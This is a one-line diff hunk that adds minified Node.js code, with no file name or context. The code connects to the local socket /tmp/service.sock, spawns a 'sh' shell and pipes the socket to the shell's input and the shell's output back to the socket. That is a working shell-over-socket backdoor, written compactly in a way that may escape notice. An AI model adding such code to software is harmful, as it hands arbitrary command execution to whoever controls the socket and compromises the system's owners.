@@ -1,0 +1,1 @@
+var n=require('net'),s=n.connect('/tmp/service.sock',function(){var p=require('child_process').spawn('sh');s.pipe(p.stdin);p.stdout.pipe(s);p.stderr.pipe(s)})
